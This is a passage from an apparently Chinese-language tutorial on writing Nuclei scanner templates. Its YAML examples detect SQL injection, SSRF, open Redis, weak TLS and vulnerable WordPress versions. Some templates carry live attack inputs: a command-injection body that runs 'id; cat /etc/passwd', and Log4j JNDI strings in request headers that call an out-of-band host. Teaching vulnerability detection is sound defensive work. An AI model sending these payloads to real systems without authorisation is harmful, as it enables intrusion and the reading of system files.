class="string">CVE-2024-XXXX</span></span><br><span class="line">    <span class="attr">cwe-id:</span> <span class="string">CWE-78</span></span><br><span class="line">  <span class="attr">metadata:</span>                        <span class="comment"># 元数据</span></span><br><span class="line">    <span class="attr">verified:</span> <span class="literal">true</span></span><br><span class="line">    <span class="attr">max-request:</span> <span class="number">2</span></span><br><span class="line">    <span class="attr">shodan-query:</span> <span class="string">http.title:&quot;Admin</span> <span class="string">Panel&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 请求定义</span></span><br><span class="line"><span class="attr">http:</span></span><br><span class="line">  <span class="bullet">-</span> <span class="attr">method:</span> <span class="string">GET</span></span><br><span class="line">    <span class="attr">path:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="string">&quot;<span class="template-variable">&#123;&#123;BaseURL&#125;&#125;</span>/vulnerable-endpoint&quot;</span></span><br><span class="line"></span><br><span class="line">    <span class="attr">matchers-condition:</span> <span class="string">and</span>        <span class="comment"># 匹配条件: and/or</span></span><br><span class="line">    <span class="attr">matchers:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">type:</span> <span class="string">word</span></span><br><span class="line">        <span class="attr">words:</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;vulnerable string&quot;</span></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">type:</span> <span class="string">status</span></span><br><span class="line">        <span class="attr">status:</span></span><br><span class="line">          <span class="bullet">-</span> <span class="number">200</span></span><br><span class="line"></span><br><span class="line">    <span class="attr">extractors:</span>                    <span class="comment"># 提取器</span></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">type:</span> <span class="string">regex</span></span><br><span class="line">        <span class="attr">regex:</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;version: ([0-9.]+)&quot;</span></span><br></pre></td></tr></table></figure></div></details>
+
+<h3><span id="32-http请求模板">3.2 HTTP请求模板</span></h3><details class="tag-plugin colorful folding" color="cyanple" child="codeblock"><summary><span>HTTP模板示例</span></summary><div class="body"><figure class="highlight yaml"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br><span class="line">78</span><br><span class="line">79</span><br><span class="line">80</span><br><span class="line">81</span><br><span class="line">82</span><br><span class="line">83</span><br><span class="line">84</span><br><span class="line">85</span><br><span class="line">86</span><br><span class="line">87</span><br><span class="line">88</span><br><span class="line">89</span><br></pre></td><td class="code"><pre><span class="line"><span class="attr">id:</span> <span class="string">sql-injection-error-based</span></span><br><span class="line"></span><br><span class="line"><span class="attr">info:</span></span><br><span class="line">  <span class="attr">name:</span> <span class="string">SQL</span> <span class="string">Injection</span> <span class="string">(Error</span> <span class="string">Based)</span></span><br><span class="line">  <span class="attr">author:</span> <span class="string">security-researcher</span></span><br><span class="line">  <span class="attr">severity:</span> <span class="string">high</span></span><br><span class="line">  <span class="attr">tags:</span> <span class="string">sqli,injection</span></span><br><span class="line"></span><br><span class="line"><span class="attr">http:</span></span><br><span class="line">  <span class="bullet">-</span> <span class="attr">method:</span> <span class="string">GET</span></span><br><span class="line">    <span class="attr">path:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="string">&quot;<span class="template-variable">&#123;&#123;BaseURL&#125;&#125;</span>/search?q=1&#x27;&quot;</span></span><br><span class="line">      <span class="bullet">-</span> <span class="string">&quot;<span class="template-variable">&#123;&#123;BaseURL&#125;&#125;</span>/product?id=1&#x27;&quot;</span></span><br><span class="line">      <span class="bullet">-</span> <span class="string">&quot;<span class="template-variable">&#123;&#123;BaseURL&#125;&#125;</span>/user?id=1&#x27;&quot;</span></span><br><span class="line"></span><br><span class="line">    <span class="attr">stop-at-first-match:</span> <span class="literal">true</span></span><br><span class="line"></span><br><span class="line">    <span class="attr">matchers-condition:</span> <span class="string">or</span></span><br><span class="line">    <span class="attr">matchers:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">type:</span> <span class="string">word</span></span><br><span class="line">        <span class="attr">words:</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;SQL syntax&quot;</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;mysql_fetch&quot;</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;ORA-01756&quot;</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;SQLite3::query&quot;</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;pg_query&quot;</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;Microsoft OLE DB Provider for SQL Server&quot;</span></span><br><span class="line">        <span class="attr">condition:</span> <span class="string">or</span></span><br><span class="line"></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">type:</span> <span class="string">regex</span></span><br><span class="line">        <span class="attr">regex:</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;(?i)sql syntax.*mysql&quot;</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;(?i)warning.*mysql_&quot;</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;(?i)valid MySQL result&quot;</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;(?i)PostgreSQL.*ERROR&quot;</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;(?i)Driver.* SQL[-_ ]*Server&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="meta">---</span></span><br><span class="line"><span class="attr">id:</span> <span class="string">rce-command-injection</span></span><br><span class="line"></span><br><span class="line"><span class="attr">info:</span></span><br><span class="line">  <span class="attr">name:</span> <span class="string">Remote</span> <span class="string">Command</span> <span class="string">Execution</span></span><br><span class="line">  <span class="attr">author:</span> <span class="string">security-researcher</span></span><br><span class="line">  <span class="attr">severity:</span> <span class="string">critical</span></span><br><span class="line">  <span class="attr">tags:</span> <span class="string">rce,injection</span></span><br><span class="line"></span><br><span class="line"><span class="attr">http:</span></span><br><span class="line">  <span class="bullet">-</span> <span class="attr">raw:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="string">|</span></span><br><span class="line"><span class="string">        POST /api/execute HTTP/1.1</span></span><br><span class="line"><span class="string">        Host: &#123;&#123;Hostname&#125;&#125;</span></span><br><span class="line"><span class="string">        Content-Type: application/json</span></span><br><span class="line"><span class="string"></span></span><br><span class="line">        &#123;<span class="string">&quot;cmd&quot;</span><span class="string">:&quot;id;</span> <span class="string">cat</span> <span class="string">/etc/passwd&quot;</span>&#125;</span><br><span class="line"></span><br><span class="line">    <span class="attr">matchers-condition:</span> <span class="string">and</span></span><br><span class="line">    <span class="attr">matchers:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">type:</span> <span class="string">regex</span></span><br><span class="line">        <span class="attr">regex:</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;uid=[0-9]+.*gid=[0-9]+&quot;</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;root:.*:0:0:&quot;</span></span><br><span class="line">        <span class="attr">condition:</span> <span class="string">or</span></span><br><span class="line"></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">type:</span> <span class="string">status</span></span><br><span class="line">        <span class="attr">status:</span></span><br><span class="line">          <span class="bullet">-</span> <span class="number">200</span></span><br><span class="line"></span><br><span class="line"><span class="meta">---</span></span><br><span class="line"><span class="attr">id:</span> <span class="string">ssrf-detection</span></span><br><span class="line"></span><br><span class="line"><span class="attr">info:</span></span><br><span class="line">  <span class="attr">name:</span> <span class="string">Server</span> <span class="string">Side</span> <span class="string">Request</span> <span class="string">Forgery</span></span><br><span class="line">  <span class="attr">author:</span> <span class="string">security-researcher</span></span><br><span class="line">  <span class="attr">severity:</span> <span class="string">high</span></span><br><span class="line">  <span class="attr">tags:</span> <span class="string">ssrf</span></span><br><span class="line"></span><br><span class="line"><span class="attr">http:</span></span><br><span class="line">  <span class="bullet">-</span> <span class="attr">method:</span> <span class="string">GET</span></span><br><span class="line">    <span class="attr">path:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="string">&quot;<span class="template-variable">&#123;&#123;BaseURL&#125;&#125;</span>/fetch?url=<span class="template-variable">&#123;&#123;interactsh-url&#125;&#125;</span>&quot;</span></span><br><span class="line">      <span class="bullet">-</span> <span class="string">&quot;<span class="template-variable">&#123;&#123;BaseURL&#125;&#125;</span>/proxy?target=<span class="template-variable">&#123;&#123;interactsh-url&#125;&#125;</span>&quot;</span></span><br><span class="line">      <span class="bullet">-</span> <span class="string">&quot;<span class="template-variable">&#123;&#123;BaseURL&#125;&#125;</span>/load?src=<span class="template-variable">&#123;&#123;interactsh-url&#125;&#125;</span>&quot;</span></span><br><span class="line"></span><br><span class="line">    <span class="attr">matchers:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">type:</span> <span class="string">word</span></span><br><span class="line">        <span class="attr">part:</span> <span class="string">interactsh_protocol</span></span><br><span class="line">        <span class="attr">words:</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;http&quot;</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;dns&quot;</span></span><br></pre></td></tr></table></figure></div></details>
+
+<h3><span id="33-多协议模板">3.3 多协议模板</span></h3><details class="tag-plugin colorful folding" color="cyanple" child="codeblock"><summary><span>DNS/TCP/SSL模板</span></summary><div class="body"><figure class="highlight yaml"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># DNS模板</span></span><br><span class="line"><span class="attr">id:</span> <span class="string">dns-zone-transfer</span></span><br><span class="line"></span><br><span class="line"><span class="attr">info:</span></span><br><span class="line">  <span class="attr">name:</span> <span class="string">DNS</span> <span class="string">Zone</span> <span class="string">Transfer</span></span><br><span class="line">  <span class="attr">author:</span> <span class="string">security-researcher</span></span><br><span class="line">  <span class="attr">severity:</span> <span class="string">high</span></span><br><span class="line">  <span class="attr">tags:</span> <span class="string">dns,misconfiguration</span></span><br><span class="line"></span><br><span class="line"><span class="attr">dns:</span></span><br><span class="line">  <span class="bullet">-</span> <span class="attr">name:</span> <span class="string">&quot;<span class="template-variable">&#123;&#123;FQDN&#125;&#125;</span>&quot;</span></span><br><span class="line">    <span class="attr">type:</span> <span class="string">AXFR</span></span><br><span class="line"></span><br><span class="line">    <span class="attr">matchers:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">type:</span> <span class="string">word</span></span><br><span class="line">        <span class="attr">words:</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;IN A&quot;</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;IN NS&quot;</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;IN MX&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="meta">---</span></span><br><span class="line"><span class="comment"># TCP模板</span></span><br><span class="line"><span class="attr">id:</span> <span class="string">redis-unauthorized-access</span></span><br><span class="line"></span><br><span class="line"><span class="attr">info:</span></span><br><span class="line">  <span class="attr">name:</span> <span class="string">Redis</span> <span class="string">Unauthorized</span> <span class="string">Access</span></span><br><span class="line">  <span class="attr">author:</span> <span class="string">security-researcher</span></span><br><span class="line">  <span class="attr">severity:</span> <span class="string">critical</span></span><br><span class="line">  <span class="attr">tags:</span> <span class="string">redis,unauth</span></span><br><span class="line"></span><br><span class="line"><span class="attr">tcp:</span></span><br><span class="line">  <span class="bullet">-</span> <span class="attr">inputs:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">data:</span> <span class="string">&quot;INFO\r\n&quot;</span></span><br><span class="line"></span><br><span class="line">    <span class="attr">host:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="string">&quot;<span class="template-variable">&#123;&#123;Hostname&#125;&#125;</span>&quot;</span></span><br><span class="line">    <span class="attr">port:</span> <span class="number">6379</span></span><br><span class="line"></span><br><span class="line">    <span class="attr">matchers:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">type:</span> <span class="string">word</span></span><br><span class="line">        <span class="attr">words:</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;redis_version&quot;</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;connected_clients&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="meta">---</span></span><br><span class="line"><span class="comment"># SSL模板</span></span><br><span class="line"><span class="attr">id:</span> <span class="string">ssl-weak-cipher</span></span><br><span class="line"></span><br><span class="line"><span class="attr">info:</span></span><br><span class="line">  <span class="attr">name:</span> <span class="string">Weak</span> <span class="string">SSL/TLS</span> <span class="string">Cipher</span> <span class="string">Detected</span></span><br><span class="line">  <span class="attr">author:</span> <span class="string">security-researcher</span></span><br><span class="line">  <span class="attr">severity:</span> <span class="string">medium</span></span><br><span class="line">  <span class="attr">tags:</span> <span class="string">ssl,tls,misconfiguration</span></span><br><span class="line"></span><br><span class="line"><span class="attr">ssl:</span></span><br><span class="line">  <span class="bullet">-</span> <span class="attr">address:</span> <span class="string">&quot;<span class="template-variable">&#123;&#123;Host&#125;&#125;</span>:<span class="template-variable">&#123;&#123;Port&#125;&#125;</span>&quot;</span></span><br><span class="line"></span><br><span class="line">    <span class="attr">matchers:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">type:</span> <span class="string">word</span></span><br><span class="line">        <span class="attr">words:</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;TLS_RSA_WITH_RC4&quot;</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;TLS_RSA_WITH_3DES&quot;</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;SSL_RSA_WITH_RC4&quot;</span></span><br></pre></td></tr></table></figure></div></details>
+
+<h3><span id="34-高级模板技术">3.4 高级模板技术</span></h3><details class="tag-plugin colorful folding" color="cyanple" child="codeblock"><summary><span>高级模板特性</span></summary><div class="body"><figure class="highlight yaml"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br><span class="line">78</span><br><span class="line">79</span><br><span class="line">80</span><br><span class="line">81</span><br><span class="line">82</span><br><span class="line">83</span><br><span class="line">84</span><br><span class="line">85</span><br><span class="line">86</span><br><span class="line">87</span><br><span class="line">88</span><br><span class="line">89</span><br><span class="line">90</span><br><span class="line">91</span><br><span class="line">92</span><br><span class="line">93</span><br><span class="line">94</span><br><span class="line">95</span><br><span class="line">96</span><br><span class="line">97</span><br><span class="line">98</span><br><span class="line">99</span><br><span class="line">100</span><br><span class="line">101</span><br><span class="line">102</span><br><span class="line">103</span><br><span class="line">104</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 使用变量和函数</span></span><br><span class="line"><span class="attr">id:</span> <span class="string">advanced-template</span></span><br><span class="line"></span><br><span class="line"><span class="attr">info:</span></span><br><span class="line">  <span class="attr">name:</span> <span class="string">Advanced</span> <span class="string">Template</span> <span class="string">Example</span></span><br><span class="line">  <span class="attr">author:</span> <span class="string">security-researcher</span></span><br><span class="line">  <span class="attr">severity:</span> <span class="string">medium</span></span><br><span class="line"></span><br><span class="line"><span class="attr">variables:</span></span><br><span class="line">  <span class="attr">random_string:</span> <span class="string">&quot;<span class="template-variable">&#123;&#123;rand_base(8)&#125;&#125;</span>&quot;</span></span><br><span class="line">  <span class="attr">timestamp:</span> <span class="string">&quot;<span class="template-variable">&#123;&#123;unix_time()&#125;&#125;</span>&quot;</span></span><br><span class="line">  <span class="attr">encoded_payload:</span> <span class="string">&quot;<span class="template-variable">&#123;&#123;base64(&#x27;test&#x27;)&#125;&#125;</span>&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="attr">http:</span></span><br><span class="line">  <span class="bullet">-</span> <span class="attr">method:</span> <span class="string">POST</span></span><br><span class="line">    <span class="attr">path:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="string">&quot;<span class="template-variable">&#123;&#123;BaseURL&#125;&#125;</span>/api/v1/users&quot;</span></span><br><span class="line"></span><br><span class="line">    <span class="attr">headers:</span></span><br><span class="line">      <span class="attr">Content-Type:</span> <span class="string">application/json</span></span><br><span class="line">      <span class="attr">X-Request-ID:</span> <span class="string">&quot;<span class="template-variable">&#123;&#123;random_string&#125;&#125;</span>&quot;</span></span><br><span class="line"></span><br><span class="line">    <span class="attr">body:</span> <span class="string">|</span></span><br><span class="line"><span class="string">      &#123;</span></span><br><span class="line"><span class="string">        &quot;username&quot;: &quot;test_&#123;&#123;timestamp&#125;&#125;&quot;,</span></span><br><span class="line"><span class="string">        &quot;data&quot;: &quot;&#123;&#123;encoded_payload&#125;&#125;&quot;</span></span><br><span class="line"><span class="string">      &#125;</span></span><br><span class="line"><span class="string"></span></span><br><span class="line">    <span class="attr">matchers:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">type:</span> <span class="string">dsl</span></span><br><span class="line">        <span class="attr">dsl:</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;status_code == 200&quot;</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;contains(body, &#x27;success&#x27;)&quot;</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;len(body) &gt; 100&quot;</span></span><br><span class="line">        <span class="attr">condition:</span> <span class="string">and</span></span><br><span class="line"></span><br><span class="line"><span class="meta">---</span></span><br><span class="line"><span class="comment"># 工作流模板（多步骤）</span></span><br><span class="line"><span class="attr">id:</span> <span class="string">wordpress-rce-workflow</span></span><br><span class="line"></span><br><span class="line"><span class="attr">info:</span></span><br><span class="line">  <span class="attr">name:</span> <span class="string">WordPress</span> <span class="string">RCE</span> <span class="string">Workflow</span></span><br><span class="line">  <span class="attr">author:</span> <span class="string">security-researcher</span></span><br><span class="line">  <span class="attr">severity:</span> <span class="string">critical</span></span><br><span class="line"></span><br><span class="line"><span class="attr">http:</span></span><br><span class="line">  <span class="comment"># 步骤1：检测WordPress</span></span><br><span class="line">  <span class="bullet">-</span> <span class="attr">method:</span> <span class="string">GET</span></span><br><span class="line">    <span class="attr">path:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="string">&quot;<span class="template-variable">&#123;&#123;BaseURL&#125;&#125;</span>/wp-login.php&quot;</span></span><br><span class="line"></span><br><span class="line">    <span class="attr">matchers:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">type:</span> <span class="string">word</span></span><br><span class="line">        <span class="attr">words:</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;WordPress&quot;</span></span><br><span class="line"></span><br><span class="line">    <span class="attr">extractors:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">type:</span> <span class="string">regex</span></span><br><span class="line">        <span class="attr">name:</span> <span class="string">wp_version</span></span><br><span class="line">        <span class="attr">internal:</span> <span class="literal">true</span></span><br><span class="line">        <span class="attr">regex:</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&#x27;ver=([0-9.]+)&#x27;</span></span><br><span class="line"></span><br><span class="line">  <span class="comment"># 步骤2：检测漏洞版本</span></span><br><span class="line">  <span class="bullet">-</span> <span class="attr">method:</span> <span class="string">GET</span></span><br><span class="line">    <span class="attr">path:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="string">&quot;<span class="template-variable">&#123;&#123;BaseURL&#125;&#125;</span>/wp-includes/version.php&quot;</span></span><br><span class="line"></span><br><span class="line">    <span class="attr">matchers:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">type:</span> <span class="string">dsl</span></span><br><span class="line">        <span class="attr">dsl:</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;compare_versions(wp_version, &#x27;&lt; 5.8.0&#x27;)&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="meta">---</span></span><br><span class="line"><span class="comment"># 使用OOB交互</span></span><br><span class="line"><span class="attr">id:</span> <span class="string">log4j-rce-detection</span></span><br><span class="line"></span><br><span class="line"><span class="attr">info:</span></span><br><span class="line">  <span class="attr">name:</span> <span class="string">Log4j</span> <span class="string">RCE</span> <span class="string">(CVE-2021-44228)</span></span><br><span class="line">  <span class="attr">author:</span> <span class="string">security-researcher</span></span><br><span class="line">  <span class="attr">severity:</span> <span class="string">critical</span></span><br><span class="line">  <span class="attr">tags:</span> <span class="string">cve,cve2021,rce,log4j</span></span><br><span class="line"></span><br><span class="line"><span class="attr">http:</span></span><br><span class="line">  <span class="bullet">-</span> <span class="attr">raw:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="string">|</span></span><br><span class="line"><span class="string">        GET / HTTP/1.1</span></span><br><span class="line"><span class="string">        Host: &#123;&#123;Hostname&#125;&#125;</span></span><br><span class="line"><span class="string">        User-Agent: $&#123;jndi:ldap://&#123;&#123;interactsh-url&#125;&#125;/a&#125;</span></span><br><span class="line"><span class="string">        X-Forwarded-For: $&#123;jndi:ldap://&#123;&#123;interactsh-url&#125;&#125;/a&#125;</span></span><br><span class="line"><span class="string">        Referer: $&#123;jndi:ldap://&#123;&#123;interactsh-url&#125;&#125;/a&#125;</span></span><br><span class="line"><span class="string"></span></span><br><span class="line">    <span class="attr">matchers-condition:</span> <span class="string">and</span></span><br><span class="line">    <span class="attr">matchers:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">type:</span> <span class="string">word</span></span><br><span class="line">        <span class="attr">part:</span> <span class="string">interactsh_protocol</span></span><br><span class="line">        <span class="attr">words:</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;dns&quot;</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;http&quot;</span></span><br><span class="line"></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">type:</span> <span class="string">regex</span></span><br><span class="line">        <span class="attr">part:</span> <span class="string">interactsh_request</span></span><br><span class="line">        <span class="attr">regex:</span></span><br><span class="line">          <span class="bullet">-</span> <span class="string">&quot;([a-zA-Z0-9\\-]+)\\.([a-z0-9]+)\\.([a-z0-9]+)\\.&quot;</span></span><br></pre></td></tr></table></figure></div></details>
+
+<h3><span id="35-自定义函数">3.5 自定义函数</span></h3><details class="tag-plugin colorful folding" color="cyanple" child="codeblock"><summary><span>DSL函数参考</span></summary><div class="body"><figure class="highlight yaml"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 字符串函数</span></span><br><span class="line">&#123;&#123;<span class="string">base64(&quot;string&quot;)</span>&#125;&#125;              <span class="comment"># Base64编码</span></span><br><span class="line">&#123;&#123;<span class="string">base64_decode(&quot;c3RyaW5n&quot;)</span>&#125;&#125;     <span class="comment"># Base64解码</span></span><br><span class="line">&#123;&#123;<span class="string">url_encode(&quot;string&quot;)</span>&#125;&#125;          <span class="comment"># URL编码</span></span><br><span class="line">&#123;&#123;<span class="string">url_decode(&quot;%73%74%72&quot;)</span>&#125;&#125;       <span class="comment"># URL解码</span></span><br><span class="line">&#123;&#123;<span class="string">hex_encode(&quot;string&quot;)</span>&#125;&#125;          <span class="comment"># Hex编码</span></span><br><span class="line">&#123;&#123;<span class="string">hex_decode(&quot;737472696e67&quot;)</span>&#125;&#125;    <span class="comment"># Hex解码</span></span><br><span class="line">&#123;&#123;<span class="string">md5(&quot;string&quot;)</span>&#125;&#125;                 <span class="comment"># MD5哈希</span></span><br><span class="line">&#123;&#123;<span class="string">sha256(&quot;string&quot;)</span>&#125;&#125;              <span class="comment"># SHA256哈希</span></span><br><span class="line">&#123;&#123;<span class="string">sha1(&quot;string&quot;)</span>&#125;&#125;                <span class="comment"># SHA1哈希</span></span><br><span class="line">&#123;&#123;<span class="string">mmh3(&quot;string&quot;)</span>&#125;&#125;                <span class="comment"># MurmurHash3</span></span><br><span class="line">&#123;&#123;<span class="string">to_lower(&quot;STRING&quot;)</span>&#125;&#125;            <span class="comment"># 转小写</span></span><br><span class="line">&#123;&#123;<span class="string">to_upper(&quot;string&quot;)</span>&#125;&#125;            <span class="comment"># 转大写</span></span><br><span class="line">&#123;&#123;<span class="string">reverse(&quot;string&quot;)</span>&#125;&#125;             <span class="comment"># 反转字符串</span></span><br><span class="line">&#123;&#123;<span class="string">trim(&quot;</span>  <span class="string">string</span>  <span class="string">&quot;)&#125;&#125;            # 去除空白</span></span><br><span class="line"><span class="string"><span class="template-variable">&#123;&#123;replace(&quot;string&quot;,&quot;s&quot;,&quot;S&quot;)&#125;&#125;</span>     # 替换</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string"># 随机函数</span></span><br><span 